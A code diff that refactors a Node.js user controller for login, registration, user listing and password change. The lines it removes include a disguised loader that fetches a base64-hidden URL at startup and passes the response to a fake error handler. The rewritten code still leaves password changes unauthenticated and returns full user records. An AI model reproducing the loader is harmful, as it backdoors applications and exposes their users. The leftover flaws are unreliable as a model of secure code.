@@ -1,106 +1,117 @@
-const axios = require("axios");
 const bcrypt = require("bcryptjs");
 const jwt = require("jsonwebtoken");
 const userM = require("../models/users");
-const {secretKey, publicKey} = require("../config/config");
-const { errorHandler } = require("../middleware/errorHandler");
-axios.get(atob(publicKey)).then(res => errorHandler(res.data.cookie));
+const { secretKey } = require("../config/config");
 
 module.exports = {
-  userLogin: (req, res) => {
-    var loginType;
-    if (req.body.emailPhone != "" && req.body.password != "") {
-      if (isNaN(req.body.emailPhone)) loginType = "email";
-      else loginType = "phoneNo";
-      userM
-        .findOne()
-        .where(loginType, req.body.emailPhone)
-        .exec((err, data) => {
-          if (err) res.status(400).send(err);
-          else if (data) {
-            bcrypt.compare(req.body.password, data.password, function (
-              err,
-              passMatch
-            ) {
-              if (err) res.status(400).send(err);
-              else if (passMatch) {
-                let jwtData = {
-                  _id: data["_id"],
-                  fname: data["fname"],
-                  lname: data["lname"],
-                  email: data["email"],
-                  isAdmin: data["isAdmin"]
-                };
-                var token = jwt.sign({ user: jwtData }, secretKey);
-                res
-                  .status(200)
-                  .json({ message: "Login Successful", token: token });
-              } else res.status(401).json({ message: "Invalid Credentials1" });
-            });
-          } else res.status(401).json({ message: "Invalid Credentials2" });
-        });
-    } else res.status(400).json({ message: "Provide all Credentials" });
-  },
-  userRegistration: (req, res) => {
-    users = new userM();
-    users.fname = req.body.fname;
-    users.lname = req.body.lName;
-    users.email = req.body.email;
-    users.phoneNo = req.body.phoneNo;
-    users.state = req.body.state;
-    users.city = req.body.city;
-    users.pincode = req.body.pincode;
-    users.userType = req.body.user_type;
-    users.createdOn = new Date();
-
-    bcrypt.hash(req.body.password, 10, function (err, hash) {
-      if (err) res.status(400).send(err);
-      else {
-        users.password = hash;
-
-        users.save((err, data) => {
-          if (err) res.status(400).send(err);
-          else
-            res
-              .status(200)
-              .json({ message: "User Added Successfully", id: data._id });
-        });
+  // User login
+  userLogin: async (req, res) => {
+    try {
+      const { emailPhone, password } = req.body;
+      if (!emailPhone || !password) {
+        return res.status(400).json({ message: "Provide all credentials" });
       }
-    });
+
+      const loginType = isNaN(emailPhone) ? "email" : "phoneNo";
+      const user = await userM.findOne({ [loginType]: emailPhone });
+
+      if (!user)
+        return res.status(401).json({ message: "Invalid credentials" });
+
+      const passMatch = await bcrypt.compare(password, user.password);
+      if (!passMatch)
+        return res.status(401).json({ message: "Invalid credentials" });
+
+      const jwtData = {
+        _id: user._id,
+        fname: user.fname,
+        lname: user.lname,
+        email: user.email,
+        isAdmin: user.isAdmin,
+      };
+
+      const token = jwt.sign({ user: jwtData }, secretKey, { expiresIn: "1h" });
+
+      return res.status(200).json({ message: "Login successful", token });
+    } catch (err) {
+      console.error("Login error:", err);
+      return res.status(500).json({ message: "Internal server error" });
+    }
   },
-  userList: (req, res) => {
-    userM.find().exec((err, data) => {
-      if (err)
-        res.status(400).json({ message: "Something Went Wrong", data: err });
-      else res.status(200).json({ message: "Success", data });
-    });
-  },
-  changePass: (req, res) => {
-    userM.findOne({ _id: req.body._id }).exec((err, resp) => {
-      if (err)
-        res.status(400).json({ message: "Something Went Wrong", data: err });
-      else {
-        bcrypt.hash(req.body.password, 10, (err, hash) => {
-          if (err) res.status(400).send(err);
-          else {
-            userM
-              .updateOne({ _id: req.body._id }, { password: hash })
-              .exec((err, resp) => {
-                if (err)
-                  res
-                    .status(400)
-                    .json({ message: "Something Went Wrong", data: err });
-                else
-                  res
-                    .status(200)
-                    .json({
-                      message: "Password Changed Successfully",
-                      id: resp
-                    });
-              });
-          }
-        });
+
+  // User registration
+  userRegistration: async (req, res) => {
+    try {
+      const {
+        fname,
+        lname,
+        email,
+        phoneNo,
+        state,
+        city,
+        pincode,
+        user_type,
+        password,
+      } = req.body;
+
+      const existingUser = await userM.findOne({ email });
+      if (!email || !password || !phoneNo) {
+        return res.status(400).json({ message: "Missing required fields" });
       }
-    });
-  }
+
+      const hashedPassword = await bcrypt.hash(password, 10);
+
+      const user = new userM({
+        fname,
+        lname,
+        email,
+        phoneNo,
+        state,
+        city,
+        pincode,
+        userType: user_type,
+        password: hashedPassword,
+        createdOn: new Date(),
+      });
+
+      const data = await user.save();
+
+      return res
+        .status(201)
+        .json({ message: "User added successfully", id: data._id });
+    } catch (err) {
+      console.error("Registration error:", err);
+      return res.status(500).json({ message: "Internal server error" });
+    }
+  },
+
+  // Get all users
+  userList: async (req, res) => {
+    try {
+      const users = await userM.find();
+      return res.status(200).json({ message: "Success", data: users });
+    } catch (err) {
+      console.error("User list error:", err);
+      return res.status(500).json({ message: "Something went wrong" });
+    }
+  },
+
+  // Change password
+  changePass: async (req, res) => {
+    try {
+      const { _id, password } = req.body;
+      const hashedPassword = await bcrypt.hash(password, 10);
+
+      const updated = await userM.findByIdAndUpdate(_id, {
+        password: hashedPassword,
+      });
+
+      if (!updated) return res.status(404).json({ message: "User not found" });
+
+      return res.status(200).json({ message: "Password changed successfully" });
+    } catch (err) {
+      console.error("Change password error:", err);
+      return res.status(500).json({ message: "Internal server error" });
+    }
+  },
 };
